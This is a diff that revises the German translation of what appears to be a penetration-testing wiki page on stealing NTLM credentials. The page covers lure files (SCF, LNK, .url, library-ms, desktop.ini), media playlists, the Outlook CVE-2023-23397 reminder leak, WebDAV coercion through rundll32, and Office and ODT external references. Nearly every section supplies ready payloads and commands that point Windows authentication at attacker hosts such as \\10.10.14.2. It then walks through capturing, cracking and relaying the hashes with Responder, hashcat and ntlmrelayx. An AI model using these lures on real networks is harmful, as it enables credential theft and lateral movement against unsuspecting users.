@@ -1,14 +1,14 @@
-# Orte zum Stehlen von NTLM-Credentials
+# <span class="translation-source-anchor" id="places-to-steal-ntlm-creds"></span>Orte zum Abgreifen von NTLM-Anmeldedaten
 
 {{#include ../../banners/hacktricks-training.md}}
 
-**Prüfe all die großartigen Ideen von [https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes/](https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes/) – vom Herunterladen einer Microsoft-Word-Datei aus dem Internet bis zur Quelle des NTLM-Leaks: https://github.com/soufianetahiri/TeamsNTLMLeak/blob/main/README.md und [https://github.com/p0dalirius/windows-coerced-authentication-methods](https://github.com/p0dalirius/windows-coerced-authentication-methods)**<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Alle großartigen Ideen von [https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes/](https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes/) ansehen – vom Herunterladen einer Microsoft-Word-Datei aus dem Internet bis hin zu NTLM-Lecks: https://github.com/soufianetahiri/TeamsNTLMLeak/blob/main/README.md und [https://github.com/p0dalirius/windows-coerced-authentication-methods](https://github.com/p0dalirius/windows-coerced-authentication-methods)**<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-### Beschreibbare SMB-Freigabe + durch Explorer ausgelöste UNC-Köder (ntlm_theft/SCF/LNK/library-ms/desktop.ini)
+### <span class="translation-source-anchor" id="writable-smb-share--explorer-triggered-unc-lures-ntlm_theftscflnklibrary-msdesktopini"></span>Beschreibbare SMB-Freigabe + durch Explorer ausgelöste UNC-Köder (ntlm_theft/SCF/LNK/library-ms/desktop.ini)
 
-Wenn du **Schreibzugriff auf eine Freigabe hast, die Benutzer oder geplante Jobs im Explorer durchsuchen**, lege Dateien ab, deren Metadaten auf deine UNC-Adresse verweisen (z. B. `\\ATTACKER\share`). Das Anzeigen des Ordners löst **implizite SMB-Authentifizierung** aus und leakt einen **NetNTLMv2-Hash** an deinen Listener.<sup>[[1]](#references)</sup>
+Wenn du **in eine Freigabe schreiben kannst, die Benutzer oder geplante Aufgaben im Explorer durchsuchen**, lege Dateien dort ab, deren Metadaten auf deine UNC-Adresse verweisen (z. B. `\\ATTACKER\share`). Beim Anzeigen des Ordners wird eine **implizite SMB-Authentifizierung** ausgelöst, wodurch ein **NetNTLMv2** -Hash an deinen Listener gesendet wird.<sup>[[1]](#references)</sup>
 
-1. **Köder generieren** (umfasst SCF/URL/LNK/library-ms/desktop.ini/Office/RTF/usw.)
+1. **Köder generieren** (unterstützt SCF/URL/LNK/library-ms/desktop.ini/Office/RTF usw.)
 
 ```bash
 git clone https://github.com/Greenwolf/ntlm_theft && cd ntlm_theft
@@ -16,7 +16,7 @@ uv add --script ntlm_theft.py xlsxwriter
 uv run ntlm_theft.py -g all -s <attacker_ip> -f lure
 ```
 
-2. **Platziere sie auf der beschreibbaren Freigabe** (in einem beliebigen Ordner, den das Opfer öffnet):
+2. **Auf der beschreibbaren Freigabe ablegen** (in einem beliebigen Ordner, den das Opfer öffnet):
 
 ```bash
 smbclient //victim/share -U 'guest%'
@@ -25,18 +25,18 @@ prompt off
 mput lure/*
 ```
 
-3. **Mithören und cracken**:
+3. **Mithören und knacken**:
 
 ```bash
 sudo responder -I <iface>          # capture NetNTLMv2
 hashcat hashes.txt /opt/SecLists/Passwords/Leaked-Databases/rockyou.txt  # autodetects mode 5600
 ```
 
-Windows kann mehrere Dateien gleichzeitig aufrufen; alles, was Explorer in der Vorschau anzeigt (`BROWSE TO FOLDER`), erfordert keine Klicks.
+Windows kann mehrere Dateien gleichzeitig abrufen; für alles, was der Explorer in der Vorschau anzeigt (`BROWSE TO FOLDER`), sind keine Klicks erforderlich.
 
-### Windows Media Player-Wiedergabelisten (.ASX/.WAX)
+### <span class="translation-source-anchor" id="windows-media-player-playlists-asxwax"></span>Windows-Media-Player-Wiedergabelisten (.ASX/.WAX)
 
-Wenn du ein Ziel dazu bringen kannst, eine Windows Media Player-Wiedergabeliste zu öffnen oder in der Vorschau anzuzeigen, die du kontrollierst, kannst du Net-NTLMv2 leaken, indem du den Eintrag auf einen UNC-Pfad verweist. WMP versucht, die referenzierten Medien über SMB abzurufen, und authentifiziert sich dabei implizit.<sup>[[3]](#references)[[4]](#references)</sup>
+Wenn du ein Ziel dazu bringen kannst, eine von dir kontrollierte Windows-Media-Player-Wiedergabeliste zu öffnen oder in der Vorschau anzuzeigen, kannst du Net‑NTLMv2 abgreifen, indem du den Eintrag auf einen UNC-Pfad verweisen lässt. Der WMP versucht, die referenzierten Medien über SMB abzurufen, und authentifiziert sich dabei implizit.<sup>[[3]](#references)[[4]](#references)</sup>
 
 Beispiel-Payload:
 
@@ -50,7 +50,7 @@ Beispiel-Payload:
 </asx>
 ```
 
-Sammel- und Crack-Vorgang:
+Ablauf zum Erfassen und Knacken:
 
 ```bash
 # Capture the authentication
@@ -60,11 +60,11 @@ sudo Responder -I <iface>
 hashcat hashes.txt /opt/SecLists/Passwords/Leaked-Databases/rockyou.txt
 ```
 
-### ZIP-eingebetteter .library-ms-NTLM-leak (CVE-2025-24071/24055)
+### <span class="translation-source-anchor" id="zip-embedded-library-ms-ntlm-leak-cve-2025-2407124055"></span>In ZIP-Datei eingebetteter .library-ms-NTLM-Leak (CVE-2025-24071/24055)
 
-Windows Explorer verarbeitet .library-ms-Dateien unsicher, wenn sie direkt aus einem ZIP-Archiv geöffnet werden. Verweist die Bibliotheksdefinition auf einen entfernten UNC-Pfad (z. B. \\attacker\share), genügt es, die .library-ms-Datei im ZIP aufzurufen oder zu durchsuchen: Explorer listet den UNC-Pfad auf und sendet dabei eine NTLM-Authentifizierung an den Angreifer. Dadurch entsteht ein NetNTLMv2-Hash, der offline geknackt oder möglicherweise weitergeleitet werden kann.<sup>[[2]](#references)</sup>
+Windows Explorer verarbeitet .library-ms-Dateien unsicher, wenn sie direkt aus einem ZIP-Archiv geöffnet werden. Wenn die Bibliotheksdefinition auf einen entfernten UNC-Pfad verweist (z. B. \\attacker\share), führt bereits das Durchsuchen/Starten der .library-ms-Datei im ZIP dazu, dass der Explorer den UNC-Pfad auflistet und NTLM-Authentifizierungsdaten an den Angreifer sendet. Dadurch erhält man einen NetNTLMv2-Hash, der offline geknackt oder möglicherweise weitergeleitet werden kann.<sup>[[2]](#references)</sup>
 
-Minimale .library-ms-Datei mit Verweis auf einen UNC-Pfad des Angreifers
+Minimale .library-ms-Datei mit Verweis auf eine Angreifer-UNC-Adresse
 
 ```xml
 <?xml version="1.0" encoding="UTF-8"?>
@@ -86,17 +86,17 @@ Minimale .library-ms-Datei mit Verweis auf einen UNC-Pfad des Angreifers
 </libraryDescription>
 ```
 
-Operative Schritte
-- Erstelle die .library-ms-Datei mit dem obigen XML (setze deine IP/Hostname).
-- Zippe sie (unter Windows: Senden an → ZIP-komprimierter Ordner) und übermittle die ZIP-Datei an das Ziel.
-- Starte einen NTLM-Capture-Listener und warte, bis das Opfer die .library-ms-Datei aus der ZIP-Datei öffnet.
+Vorgehensweise
+- Erstelle die .library-ms-Datei mit dem obigen XML (lege deine IP-Adresse/deinen Hostnamen fest).
+- Verpacke sie in eine ZIP-Datei (unter Windows: „Senden an“ → „ZIP-komprimierter Ordner“) und übermittle die ZIP-Datei an das Ziel.
+- Starte einen NTLM-Erfassungs-Listener und warte, bis das Opfer die .library-ms-Datei aus dem ZIP-Archiv öffnet.
 
 
-### Outlook-Kalendererinnerung: Soundpfad (CVE-2023-23397) – Zero-Click-Net-NTLMv2-Leak
+### <span class="translation-source-anchor" id="outlook-calendar-reminder-sound-path-cve-2023-23397--zeroclick-netntlmv2-leak"></span>Pfad zur Outlook-Kalendererinnerung (CVE-2023-23397) – Net‑NTLMv2-Leak ohne Klick
 
-Microsoft Outlook für Windows verarbeitete die erweiterte MAPI-Eigenschaft PidLidReminderFileParameter in Kalendereinträgen. Wenn diese Eigenschaft auf einen UNC-Pfad verwies (z. B. \\attacker\share\alert.wav), stellte Outlook beim Auslösen der Erinnerung eine Verbindung zur SMB-Freigabe her und leakte dabei den Net-NTLMv2 des Benutzers – ganz ohne Klick. Dies wurde am 14. März 2023 gepatcht, ist aber für ältere/unveränderte Systeme und die historische Incident Response weiterhin hochrelevant.<sup>[[5]](#references)</sup>
+Microsoft Outlook für Windows verarbeitete die erweiterte MAPI-Eigenschaft PidLidReminderFileParameter in Kalendereinträgen. Wenn diese Eigenschaft auf einen UNC-Pfad verweist (z. B. \\attacker\share\alert.wav), würde Outlook beim Auslösen der Erinnerung die SMB-Freigabe kontaktieren und Net‑NTLMv2 des Benutzers ohne jeden Klick preisgeben. Dies wurde am 14. März 2023 behoben, ist aber für ältere oder nicht aktualisierte Systeme und die Untersuchung früherer Sicherheitsvorfälle weiterhin sehr relevant.<sup>[[5]](#references)</sup>
 
-Schnelle Exploitation mit PowerShell (Outlook COM):
+Schnelle Ausnutzung mit PowerShell (Outlook-COM):
 
 ```powershell
 # Run on a host with Outlook installed and a configured mailbox
@@ -105,22 +105,22 @@ Send-CalendarNTLMLeak -recipient user@example.com -remotefilepath "\\10.10.14.2\
 # Variants supported by the PoC include \\host@80\file.wav and \\host@SSL@443\file.wav
 ```
 
-Listener-Seite:
+Auf der Listener-Seite:
 
 ```bash
 sudo responder -I eth0  # or impacket-smbserver to observe connections
 ```
 
-Notizen
-- Ein Opfer muss lediglich Outlook für Windows geöffnet haben, wenn die Erinnerung ausgelöst wird.
-- Der Leak liefert Net-NTLMv2, das sich für Offline-Cracking oder Relay eignet (nicht für Pass-the-Hash).
+Hinweise
+- Auf dem Gerät des Opfers muss lediglich Outlook für Windows laufen, wenn die Erinnerung ausgelöst wird.
+- Das Leck liefert Net‑NTLMv2, das sich für Offline-Cracking oder Relay-Angriffe eignet (nicht für Pass-the-Hash).
 
 
-### .LNK/.URL symbolbasierter Zero-Click-NTLM-Leak (CVE‑2025‑50154 – Umgehung von CVE‑2025‑24054)
+### <span class="translation-source-anchor" id="lnkurl-icon-based-zeroclick-ntlm-leak-cve202550154--bypass-of-cve202524054"></span>NTLM-Leck ohne Klick durch .LNK/.URL-Symbole (CVE‑2025‑50154 – Umgehung von CVE‑2025‑24054)
 
-Windows Explorer rendert Verknüpfungssymbole automatisch. Neuere Untersuchungen haben gezeigt, dass es selbst nach Microsofts Patch vom April 2025 für UNC-Symbolverknüpfungen weiterhin möglich war, NTLM-Authentifizierung ohne Klicks auszulösen, indem das Verknüpfungsziel auf einem UNC-Pfad gehostet und das Symbol lokal belassen wurde (der Patch-Bypass erhielt die CVE-2025-50154). Schon das Anzeigen des Ordners veranlasst Explorer, Metadaten vom Remote-Ziel abzurufen und dabei NTLM an den SMB-Server des Angreifers zu senden.<sup>[[6]](#references)</sup>
+Der Windows-Explorer rendert Verknüpfungssymbole automatisch. Jüngste Untersuchungen haben gezeigt, dass es selbst nach Microsofts Patch vom April 2025 für Verknüpfungen mit UNC-Symbolpfaden noch möglich war, eine NTLM-Authentifizierung ohne Klicks auszulösen, indem das Verknüpfungsziel auf einem UNC-Pfad gehostet und das Symbol lokal gespeichert wurde (die Patch-Umgehung erhielt die Kennung CVE‑2025‑50154). Schon das Anzeigen des Ordners veranlasst den Explorer, Metadaten vom entfernten Ziel abzurufen und dabei NTLM an den SMB-Server des Angreifers zu senden.<sup>[[6]](#references)</sup>
 
-Minimale Internetverknüpfungs-Payload (.url):
+Minimale Internetverknüpfungs-Nutzlast (.url):
 
 ```ini
 [InternetShortcut]
@@ -129,7 +129,7 @@ IconFile=\\10.10.14.2\share\icon.ico
 IconIndex=0
 ```
 
-Shortcut-Payload (.lnk) per PowerShell programmieren:
+Programmverknüpfungs-Nutzlast (.lnk) mit PowerShell:
 
 ```powershell
 $lnk = "$env:USERPROFILE\Desktop\lab.lnk"
@@ -140,53 +140,53 @@ $sc.IconLocation = "C:\\Windows\\System32\\SHELL32.dll" # local icon to bypass U
 $sc.Save()
 ```
 
-Delivery-Ideen
-- Lege die Verknüpfung in ein ZIP-Archiv und bringe das Opfer dazu, darin zu navigieren.
-- Platziere die Verknüpfung auf einer beschreibbaren Freigabe, die das Opfer öffnen wird.
-- Kombiniere sie mit anderen Köderdateien im selben Ordner, damit der Explorer die Elemente in der Vorschau anzeigt.
+Ideen zur Verteilung
+- Die Verknüpfung in eine ZIP-Datei packen und das Opfer dazu bringen, deren Inhalt anzusehen.
+- Die Verknüpfung auf einer beschreibbaren Freigabe ablegen, die das Opfer öffnen wird.
+- Weitere Köderdateien im selben Ordner ablegen, damit der Explorer eine Vorschau der Elemente anzeigt.
 
-### No-click .LNK-NTLM-leak über den ExtraData-Iconpfad (CVE‑2026‑25185)
+### <span class="translation-source-anchor" id="no-click-lnk-ntlm-leak-via-extradata-icon-path-cve202625185"></span>NTLM-Leck ohne Klick durch .LNK über den ExtraData-Symbolpfad (CVE‑2026‑25185)
 
-Windows lädt `.lnk`-Metadaten bereits beim **Anzeigen/in der Vorschau** (Rendern des Symbols), nicht erst bei der Ausführung. CVE‑2026‑25185 zeigt einen Parsing-Pfad, bei dem **ExtraData**-Blöcke die Shell dazu veranlassen, einen Iconpfad aufzulösen und **beim Laden** auf das Dateisystem zuzugreifen. Ist der Pfad remote, wird dabei ausgehendes NTLM ausgelöst.
+Windows lädt `.lnk`-Metadaten beim **Anzeigen/Vorschau** (Symbolrendering), nicht nur bei der Ausführung. CVE‑2026‑25185 zeigt einen Parsing-Pfad, bei dem **ExtraData** -Blöcke die Shell dazu veranlassen, einen Symbolpfad aufzulösen und **beim Laden** auf das Dateisystem zuzugreifen. Ist der Pfad entfernt, wird dabei NTLM nach außen gesendet.
 
 Wichtige Auslösebedingungen (beobachtet in `CShellLink::_LoadFromStream`):
-- **DARWIN_PROPS** (`0xa0000006`) in ExtraData einschließen (Voraussetzung für die Routine zur Aktualisierung des Symbols).
+- **DARWIN_PROPS** (`0xa0000006`) in ExtraData einschließen (Schranke für die Symbolaktualisierungsroutine).
 - **ICON_ENVIRONMENT_PROPS** (`0xa0000007`) mit befülltem **TargetUnicode** einschließen.
-- Der Loader erweitert Umgebungsvariablen in `TargetUnicode` und ruft `PathFileExistsW` für den resultierenden Pfad auf.
+- Der Loader expandiert Umgebungsvariablen in `TargetUnicode` und ruft für den resultierenden Pfad `PathFileExistsW` auf.
 
-Wird `TargetUnicode` zu einem UNC-Pfad aufgelöst (z. B. `\\attacker\share\icon.ico`), löst bereits das bloße Anzeigen eines Ordners mit der Verknüpfung eine ausgehende Authentifizierung aus. Derselbe Ladepfad kann auch durch **Indizierung** und **AV-Scans** ausgelöst werden und stellt damit eine praktische No-click-Angriffsfläche für einen leak dar.<sup>[[7]](#references)</sup>
+Wird `TargetUnicode` zu einem UNC-Pfad aufgelöst (z. B. `\\attacker\share\icon.ico`), löst bereits das **Anzeigen eines Ordners** , der die Verknüpfung enthält, eine ausgehende Authentifizierung aus. Derselbe Ladepfad kann auch durch **Indizierung** und **Virenschutz-Scans** ausgelöst werden, wodurch eine praktische Angriffsfläche für Lecks ohne Klick entsteht.<sup>[[7]](#references)</sup>
 
-Im Projekt **LnkMeMaybe** stehen Recherche-Tools (Parser/Generator/UI) zur Verfügung, mit denen sich diese Strukturen ohne die Windows-GUI erstellen und untersuchen lassen.<sup>[[8]](#references)</sup>
+Im Projekt **LnkMeMaybe** stehen Recherchewerkzeuge (Parser/Generator/Benutzeroberfläche) zur Verfügung, um diese Strukturen ohne die Windows-GUI zu erstellen und zu untersuchen.<sup>[[8]](#references)</sup>
 
 
-### WebDAV-Auth-Coercion / Validierung von Zugangsdaten über `davclnt.dll,DavSetCookie`
+### <span class="translation-source-anchor" id="webdav-auth-coercion--credential-validation-via-davclntdlldavsetcookie"></span>WebDAV-Authentifizierungszwang / Anmeldeinformationenvalidierung über `davclnt.dll,DavSetCookie`
 
-Der native **WebDAV-Client** lässt sich missbrauchen, um die aktuelle Anmeldesitzung zur Authentifizierung bei einem beliebigen **HTTP/WebDAV**-Endpunkt zu zwingen:
+Der native **WebDAV-Client** lässt sich missbrauchen, um die aktuelle Anmeldesitzung zur Authentifizierung bei einem beliebigen **HTTP/WebDAV** -Endpunkt zu zwingen:
 
 ```cmd
 rundll32.exe davclnt.dll,DavSetCookie <HOST> http://<TARGET>/C$/Windows
 ```
 
 Warum das nützlich ist:
-- Gegen einen **vom Angreifer kontrollierten WebDAV-Server** kann dies **NTLM über HTTP** auslösen, ohne einen eigenen Client bereitzustellen.
-- Gegen **interne Hosts** ist dies eine unauffällige Möglichkeit, zu **überprüfen, wo gestohlene Anmeldedaten akzeptiert werden**, bevor man sich lateral weiterbewegt.<sup>[[9]](#references)</sup>
-- Der Befehl ist eine gute Alternative, wenn **SMB-Egress gefiltert** wird, **HTTP/WebDAV** aber weiterhin erreichbar ist.
+- Auf einem **vom Angreifer kontrollierten WebDAV-Server** lässt sich so **NTLM über HTTP** auslösen, ohne einen eigenen Client bereitzustellen.
+- Bei **internen Hosts** ist dies eine unauffällige Möglichkeit, zu **überprüfen, wo gestohlene Anmeldeinformationen akzeptiert werden** , bevor man sich lateral weiterbewegt.<sup>[[9]](#references)</sup>
+- Der Befehl ist eine gute Alternative, wenn **ausgehender SMB-Verkehr gefiltert wird** , **HTTP/WebDAV** aber weiterhin erreichbar ist.
 
 Hinweise zum Betrieb:
-- Der Dienst **WebClient** muss auf dem Quellhost ausgeführt werden.
-- `rundll32.exe` lädt `davclnt.dll` und lässt Windows die WebDAV-Authentifizierung mit den **Anmeldedaten des aktuellen Benutzers** durchführen.<sup>[[10]](#references)</sup>
-- Wenn Sie auf eine Infrastruktur verweisen, die Sie kontrollieren, verwenden Sie einen NTLM-fähigen HTTP-Listener/Relay wie:
+- Der **WebClient** -Dienst muss auf dem Quellhost ausgeführt werden.
+- `rundll32.exe` lädt `davclnt.dll`, woraufhin Windows die WebDAV-Authentifizierung mit den **Anmeldeinformationen des aktuellen Benutzers** durchführt.<sup>[[10]](#references)</sup>
+- Wenn Sie auf eine von Ihnen kontrollierte Infrastruktur verweisen, verwenden Sie einen NTLM-fähigen HTTP-Listener bzw. ein entsprechendes Relay, zum Beispiel:
 
 ```bash
 # Capture or relay NTLM over HTTP/WebDAV
 ntlmrelayx.py -t smb://<TARGET> --http-port 80
 ```
 
-Aus Detection-Sicht sind wiederholte Ausführungen von `rundll32.exe davclnt.dll,DavSetCookie` gegen viele interne Systeme ein starkes Signal für **Credential-Validierung / Vorbereitung einer spray-artigen lateralen Bewegung** und nicht für normales Nutzerverhalten.<sup>[[9]](#references)[[11]](#references)</sup>
+Aus Sicht der Erkennung sind wiederholte Ausführungen von `rundll32.exe davclnt.dll,DavSetCookie` gegen zahlreiche interne Systeme ein starkes Indiz für die **Validierung von Anmeldeinformationen bzw. die Vorbereitung lateraler Bewegungen nach Art eines Password-Sprays** und nicht für normales Benutzerverhalten.<sup>[[9]](#references)[[11]](#references)</sup>
 
-### Remote-Benachrichtigungs-URIs für WebDAV-NTLM-Coercion
+### <span class="translation-source-anchor" id="remote-notification-uris-for-webdav-ntlm-coercion"></span>Remote-Benachrichtigungs-URIs zur Erzwingung von WebDAV-NTLM-Authentifizierung
 
-Wenn eine Anwendung remote konfigurierte Popup- oder Web-View-Adressen dereferenziert, kann eine `file://`-Adresse ausgehende Authentifizierung erzwingen, **ohne dass ein Dokument geöffnet oder eine ausführbare Payload ausgeführt wird**. Im AOMEI-Fall verwies eine Ein-Pixel-Benachrichtigung auf einen Remote-DavWWWRoot-WebDAV-Pfad. Windows versuchte, sich über integrierte Authentifizierung an dieser Adresse zu authentifizieren und legte dabei eine NetNTLMv2-Challenge-Response offen. Auslöser war die URI-Dereferenzierung, nicht die Sichtbarkeit des Popups; dies hängt weiterhin vom URI-Handler der Anwendung, dem [Windows-WebClient-Verhalten](../../network-services-pentesting/pentesting-web/put-method-webdav.md#client-side-webdav-delivery-and-execution) und der Richtlinie für ausgehende Authentifizierung ab.<sup>[[16]](#references)</sup>
+Wenn eine Anwendung remote konfigurierte Popup- oder Webview-Adressen aufruft, kann eine `file://`-Adresse eine ausgehende Authentifizierung erzwingen, **ohne dass ein Dokument geöffnet oder eine ausführbare Nutzlast gestartet wird**. Im AOMEI-Fall verwies eine Ein-Pixel-Benachrichtigung auf einen entfernten WebDAV-Pfad unter `DavWWWRoot`. Windows versuchte, sich an dieser Adresse mit integrierter Authentifizierung anzumelden, und legte dabei eine NetNTLMv2-Challenge-Response offen. Auslöser war das Aufrufen der URI, nicht die Sichtbarkeit des Popups; es hängt weiterhin vom URI-Handler der Anwendung, dem [Verhalten des Windows WebClient](../../network-services-pentesting/pentesting-web/put-method-webdav.md#client-side-webdav-delivery-and-execution), und der Richtlinie für ausgehende Authentifizierung ab.<sup>[[16]](#references)</sup>
 
 ```ini
 [PopWindow1]
@@ -196,37 +196,37 @@ Height=1
 Priority=9999
 ```
 
-Im Gegensatz zur oben beschriebenen command-basierten Coercion erfordert dieser Einstiegspunkt die Kontrolle über eine [Software-Benachrichtigungskonfiguration](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#notification-configuration-as-a-second-update-trigger). Das Ein-Pixel-Fenster und die hohe Priorität zeigen, dass eine unauffällige Benachrichtigung den Client dennoch dazu bringen kann, die URI zu dereferenzieren.<sup>[[16]](#references)</sup>
+Anders als bei der oben beschriebenen befehlsbasierten Erzwingung setzt dieser Einstiegspunkt die Kontrolle über eine [Konfiguration für Softwarebenachrichtigungen](../windows-local-privilege-escalation/abusing-auto-updaters-and-ipc.md#notification-configuration-as-a-second-update-trigger) voraus. Das Ein-Pixel-Fenster und die hohe Priorität zeigen, dass eine unauffällige Benachrichtigung den Client dennoch dazu bringen kann, die URI aufzurufen.<sup>[[16]](#references)</sup>
 
-### Office-Remote-Template-Injection (.docx/.dotm), um NTLM zu erzwingen
+### <span class="translation-source-anchor" id="office-remote-template-injection-docxdotm-to-coerce-ntlm"></span>Einfügen einer Office-Vorlage aus der Ferne (.docx/.dotm), um NTLM zu erzwingen
 
-Office-Dokumente können auf eine externe Vorlage verweisen. Wenn du die angefügte Vorlage auf einen UNC-Pfad setzt, authentifiziert sich das Öffnen des Dokuments über SMB.
+Office-Dokumente können auf eine externe Vorlage verweisen. Wenn Sie die angefügte Vorlage auf einen UNC-Pfad setzen, authentifiziert sich der Benutzer beim Öffnen des Dokuments über SMB.
 
 Minimale Änderungen an DOCX-Beziehungen (innerhalb von word/):
 
-1) Bearbeite word/settings.xml und füge den Verweis auf die angefügte Vorlage hinzu:
+1) Bearbeiten Sie word/settings.xml und fügen Sie den Verweis auf die angefügte Vorlage hinzu:
 
 ```xml
 <w:attachedTemplate r:id="rId1337" xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main" xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships"/>
 ```
 
-2) Bearbeite word/_rels/settings.xml.rels und verweise rId1337 auf deinen UNC-Pfad:
+2) Bearbeiten Sie word/_rels/settings.xml.rels und verweisen Sie rId1337 auf Ihren UNC-Pfad:
 
 ```xml
 <Relationship Id="rId1337" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="\\\\10.10.14.2\\share\\template.dotm" TargetMode="External" xmlns="http://schemas.openxmlformats.org/package/2006/relationships"/>
 ```
 
-3) Packe es erneut als .docx und liefere es aus. Starte deinen SMB-Capture-Listener und warte, bis die Datei geöffnet wird.
+3) Packen Sie die Datei wieder als .docx und stellen Sie sie bereit. Starten Sie Ihren SMB-Capture-Listener und warten Sie, bis die Datei geöffnet wird.
 
-### Externes ODT-Objekt für SMB-Authentifizierung
+### <span class="translation-source-anchor" id="odt-external-object-for-smb-authentication"></span>ODT-externes Objekt für SMB-Authentifizierung
 
-Wenn ein Dokument-Upload-Pfad `.odt` akzeptiert, das Ziel aber keine Office-`.docx`-Dateien öffnet, verwende statt einer Office-Vorlage ein externes OpenDocument-Objekt. Metasploits `auxiliary/fileformat/odt_badodt` erzeugt ein ODT, dessen `content.xml` eine `draw:object`-Referenz enthält, die beim Öffnen geladen wird, wie im Beispiel unten. Setze `LHOST` auf den SMB-Listener, lade das ODT über den zulässigen Workflow hoch und fange die ausgehende NetNTLMv2-Antwort ab, wenn ein Benutzer oder Dokumentprozessor es öffnet. Eine Prüfung der Dateinamenerweiterung untersucht diese eingebettete URL nicht; eingehende NTLM-Beschränkungen auf dem Ziel verhindern nicht zwangsläufig ausgehende Authentifizierung.<sup>[[15]](#references)</sup>
+Wenn ein Dokument-Upload-Pfad `.odt` akzeptiert, das Ziel aber keine Office-Dateien im Format `.docx` öffnet, verwenden Sie statt einer Office-Vorlage ein externes OpenDocument-Objekt. Metasploits `auxiliary/fileformat/odt_badodt` erstellt eine ODT-Datei, deren `content.xml` einen Verweis `draw:object` enthält, der beim Laden aufgerufen wird und dem folgenden ähnelt. Legen Sie `LHOST` auf den SMB-Listener fest, laden Sie die ODT-Datei über den zugelassenen Workflow hoch und erfassen Sie die ausgehende NetNTLMv2-Antwort, wenn ein Benutzer oder Dokumentprozessor sie öffnet. Eine Prüfung der Dateinamenerweiterung untersucht diese eingebettete URL nicht; NTLM-Einschränkungen für eingehende Verbindungen auf dem Ziel verhindern nicht zwangsläufig die ausgehende Authentifizierung.<sup>[[15]](#references)</sup>
 
 ```xml
 <draw:object xlink:href="file://<attacker-ip>/test.jpg" xlink:type="simple" xlink:show="embed" xlink:actuate="onLoad"/>
 ```
 
-Für Ideen nach dem Capture zum Relaying oder Missbrauch von NTLM siehe:
+Ideen für den Umgang mit oder den Missbrauch von NTLM nach der Erfassung finden Sie hier:
 
 {{#ref}}
 README.md
@@ -234,19 +234,19 @@ README.md
 
 
 ## <span class="translation-source-anchor" id="references"></span>Quellen
-- [1] [HTB: Breach – Beschreibbare Freigabe als Köder + Responder-Erfassung → NetNTLMv2 knacken → Kerberoast svc_mssql](https://0xdf.gitlab.io/2026/02/10/htb-breach.html)
-- [2] [HTB Fluffy – ZIP-.library‑ms-Auth-leak (CVE‑2025‑24071/24055) → GenericWrite → AD CS ESC16 zu DA (0xdf)](https://0xdf.gitlab.io/2025/09/20/htb-fluffy.html)
-- [3] [HTB: Media — WMP-NTLM-leak → NTFS-Junction zu Webroot-RCE → FullPowers + GodPotato zu SYSTEM](https://0xdf.gitlab.io/2025/09/04/htb-media.html)
-- [4] [Morphisec – 5 NTLM-Schwachstellen: Ungepatchte Privilegieneskalationsbedrohungen bei Microsoft](https://www.morphisec.com/blog/5-ntlm-vulnerabilities-unpatched-privilege-escalation-threats-in-microsoft/)
-- [5] [MSRC – Microsoft behebt Outlook-EoP (CVE‑2023‑23397) und erklärt den NTLM-leak über PidLidReminderFileParameter](https://www.microsoft.com/en-us/msrc/blog/2023/03/microsoft-mitigates-outlook-elevation-of-privilege-vulnerability/)
-- [6] [Cymulate – Zero-Click, ein NTLM: Umgehung des Microsoft-Sicherheitspatches (CVE‑2025‑50154)](https://cymulate.com/blog/zero-click-one-ntlm-microsoft-security-patch-bypass-cve-2025-50154/)
+- [1] [HTB: Breach – Beschreibbare Freigabe als Köder + Responder-Erfassung → NetNTLMv2 knacken → Kerberoast für svc_mssql](https://0xdf.gitlab.io/2026/02/10/htb-breach.html)
+- [2] [HTB Fluffy – Authentifizierungsleck durch ZIP-.library‑ms (CVE‑2025‑24071/24055) → GenericWrite → AD CS ESC16 bis DA (0xdf)](https://0xdf.gitlab.io/2025/09/20/htb-fluffy.html)
+- [3] [HTB: Media — WMP-NTLM-Leck → NTFS-Junction zum Webroot-RCE → FullPowers + GodPotato bis SYSTEM](https://0xdf.gitlab.io/2025/09/04/htb-media.html)
+- [4] [Morphisec – 5 NTLM-Schwachstellen: Ungepatchte Bedrohungen durch Rechteausweitung in Microsoft](https://www.morphisec.com/blog/5-ntlm-vulnerabilities-unpatched-privilege-escalation-threats-in-microsoft/)
+- [5] [MSRC – Microsoft entschärft Outlook-EoP (CVE‑2023‑23397) und erläutert das NTLM-Leck über PidLidReminderFileParameter](https://www.microsoft.com/en-us/msrc/blog/2023/03/microsoft-mitigates-outlook-elevation-of-privilege-vulnerability/)
+- [6] [Cymulate – Zero-Click, ein NTLM: Umgehung eines Microsoft-Sicherheitspatches (CVE‑2025‑50154)](https://cymulate.com/blog/zero-click-one-ntlm-microsoft-security-patch-bypass-cve-2025-50154/)
 - [7] [TrustedSec – LnkMeMaybe: Eine Untersuchung von CVE‑2026‑25185](https://trustedsec.com/blog/lnkmemaybe-a-review-of-cve-2026-25185)
-- [8] [TrustedSec-LnkMeMaybe-Tooling](https://github.com/trustedsec/LnkMeMaybe)
-- [9] [Rapid7 – Wenn der IT-Support anruft: Analyse einer ModeloRAT-Kampagne von Teams bis zur Domain-Kompromittierung](https://www.rapid7.com/blog/post/tr-it-support-dissecting-modelorat-campaign-microsoft-teams-compromise)
+- [8] [TrustedSec LnkMeMaybe-Tools](https://github.com/trustedsec/LnkMeMaybe)
+- [9] [Rapid7 – Wenn der IT-Support anruft: Analyse einer ModeloRAT-Kampagne von Teams bis zur Kompromittierung der Domäne](https://www.rapid7.com/blog/post/tr-it-support-dissecting-modelorat-campaign-microsoft-teams-compromise)
 - [10] [Microsoft Learn – davclnt.h-Header](https://learn.microsoft.com/en-us/windows/win32/api/davclnt/)
 - [11] [Splunk – Windows-Rundll32-WebDAV-Anfrage](https://research.splunk.com/endpoint/320099b7-7eb1-4153-a2b4-decb53267de2/)
-- [12] [osandamalith.com - Interessante Orte zum Stehlen von NetNTLM-Hashes](https://osandamalith.com/2017/03/24/places-of-interest-in-stealing-netntlm-hashes)
